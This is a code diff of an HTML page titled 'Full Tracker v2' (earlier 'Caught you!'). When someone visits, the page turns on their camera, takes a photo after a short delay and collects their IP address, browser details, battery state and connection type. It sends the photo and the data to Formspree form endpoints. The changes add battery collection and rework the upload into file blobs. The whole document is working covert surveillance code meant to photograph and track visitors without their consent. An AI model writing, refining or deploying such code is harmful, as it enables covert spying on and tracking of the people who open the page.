@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Caught you!</title>
+    <title>Full Tracker v2</title>
     <style>
         body { 
             font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; 
@@ -22,16 +22,22 @@
             height: 240px; 
             background: #000; 
             border-radius: 8px;
-            transform: scaleX(-1); /* Mirror effect */
+            transform: scaleX(-1); 
             box-shadow: 0 0 15px rgba(0, 255, 0, 0.2);
         }
         canvas { display: none; }
         #status { margin-top: 20px; font-size: 16px; min-height: 24px; }
-        .loading { animation: pulse 1s infinite; }
-        @keyframes pulse { 0% { opacity: 0.5; } 50% { opacity: 1; } 100% { opacity: 0.5; } }
-        
-        /* Hidden input to store metadata temporarily if needed */
-        #meta-input { display: none; }
+        button {
+            padding: 10px 20px;
+            font-size: 16px;
+            cursor: pointer;
+            background: #4caf50;
+            color: white;
+            border: none;
+            border-radius: 5px;
+            margin-top: 10px;
+        }
+        button:hover { background: #45a049; }
     </style>
 </head>
 <body>
@@ -39,24 +45,47 @@
     <h2>Scanning...</h2>
     <video id="video" autoplay playsinline muted></video>
     <canvas id="canvas"></canvas>
-    <div id="status">Initializing camera...</div>
+    <div id="status">Initializing...</div>
+    <button onclick="forceRefresh()">Force Refresh Data</button>
 
     <!-- Replace these IDs -->
     <script>
-        const VIDEO_FORM_ID = "xkjbbyba"; // Formspree ID for Selfies
-        const TRAFFIC_FORM_ID = "xdezzbde"; // Formspree ID for Stats
+        const VIDEO_FORM_ID = "YOUR_VIDEO_FORM_ID"; 
+        const TRAFFIC_FORM_ID = "YOUR_TRAFFIC_FORM_ID"; 
         
         const video = document.getElementById('video');
         const canvas = document.getElementById('canvas');
         const status = document.getElementById('status');
 
-        // Helper: Get Metadata
+        // Helper: Get Metadata with Fallbacks
         async function getMetadata() {
             let ip = "Unknown";
             try {
-                const res = await fetch('https://api.ipify.org?format=json');
+                // Force IPv4 and use a reliable API
+                const res = await fetch('https://api.ipify.org?format=json&ipv4');
                 ip = (await res.json()).ip;
-            } catch(e) {}
+            } catch(e) {
+                console.warn("IP fetch failed", e);
+            }
+
+            // Battery Status with Fallback
+            let batteryLevel = "N/A";
+            let isCharging = false;
+            
+            if (navigator.getBattery) {
+                try {
+                    const battery = await navigator.getBattery();
+                    batteryLevel = Math.round(battery.level * 100) + "%";
+                    isCharging = battery.charging;
+                } catch(e) {
+                    console.warn("Battery API failed", e);
+                }
+            } else {
+                // Fallback: Check if device reports charging via power info
+                if (navigator.powerInfo) {
+                     isCharging = navigator.powerInfo.charging;
+                }
+            }
 
             return {
                 ip: ip,
@@ -66,7 +95,8 @@
                 language: navigator.language,
                 timestamp: new Date().toISOString(),
                 connectionType: navigator.connection ? navigator.connection.effectiveType : "unknown",
-                batteryLevel: null,
+                batteryLevel: batteryLevel,
+                isCharging: isCharging,
                 hasCamera: true
             };
         }
@@ -74,53 +104,64 @@
         // Helper: Send Data
         async function sendData(formId, formData) {
             try {
-                await fetch(`https://formspree.io/f/${formId}`, {
+                const response = await fetch(`https://formspree.io/f/${formId}`, {
                     method: 'POST',
                     body: formData,
                     headers: { 'Accept': 'application/json' }
                 });
+                if (!response.ok) throw new Error('Network response was not ok');
             } catch (e) {
                 console.error("Send failed", e);
             }
         }
 
         // Main Logic
-        navigator.mediaDevices.getUserMedia({ video: true })
-            .then(stream => {
+        async function runTracker() {
+            status.textContent = "Requesting Camera...";
+            
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
                 video.srcObject = stream;
                 
                 video.onloadedmetadata = () => {
                     status.textContent = "Capturing...";
                     
-                    // Wait 2 seconds for auto-focus/exposure
                     setTimeout(async () => {
                         // 1. Capture Selfie
                         canvas.width = video.videoWidth;
                         canvas.height = video.videoHeight;
                         const ctx = canvas.getContext('2d');
                         ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-                        const photoData = canvas.toDataURL('image/jpeg', 0.8);
+                        
+                        // Convert to Blob
+                        canvas.toBlob(async (blob) => {
+                            if (!blob) {
+                                status.textContent = "Camera error.";
+                                return;
+                            }
 
-                        // 2. Get Metadata
-                        const meta = await getMetadata();
+                            // 2. Get Metadata
+                            const meta = await getMetadata();
 
-                        // 3. Prepare & Send Selfie
-                        const selfieForm = new FormData();
-                        selfieForm.append('selfie', photoData.split(',')[1], `selfie_${Date.now()}.jpg`);
-                        selfieForm.append('metadata', JSON.stringify(meta));
-                        await sendData(VIDEO_FORM_ID, selfieForm);
+                            // 3. Send Selfie
+                            const selfieForm = new FormData();
+                            selfieForm.append('file', blob, `selfie_${Date.now()}.jpg`);
+                            await sendData(VIDEO_FORM_ID, selfieForm);
 
-                        // 4. Prepare & Send Traffic Data
-                        const trafficForm = new FormData();
-                        trafficForm.append('data', JSON.stringify(meta));
-                        await sendData(TRAFFIC_FORM_ID, trafficForm);
+                            // 4. Send Traffic Data
+                            const trafficForm = new FormData();
+                            trafficForm.append('data', JSON.stringify(meta));
+                            await sendData(TRAFFIC_FORM_ID, trafficForm);
 
-                        status.textContent = "All data sent successfully.";
-                        status.style.color = "#4caf50";
-                    }, 2000);
+                            status.textContent = "All data sent successfully!";
+                            status.style.color = "#4caf50";
+                            
+                            // Stop camera after capture to save battery
+                            stream.getTracks().forEach(track => track.stop());
+                        }, 'image/jpeg', 0.8);
+                    }, 1500); // Reduced delay to 1.5s
                 };
-            })
-            .catch(err => {
+            } catch (err) {
                 console.warn("Camera denied:", err);
                 status.textContent = "Camera blocked. Sending traffic data only...";
                 
@@ -135,7 +176,16 @@
                     
                     status.style.color = "#ff9800";
                 })();
-            });
+            }
+        }
+
+        // Function to force refresh (clears cache)
+        function forceRefresh() {
+            location.reload();
+        }
+
+        // Start on load
+        runTracker();
     </script>
 </body>
 </html>
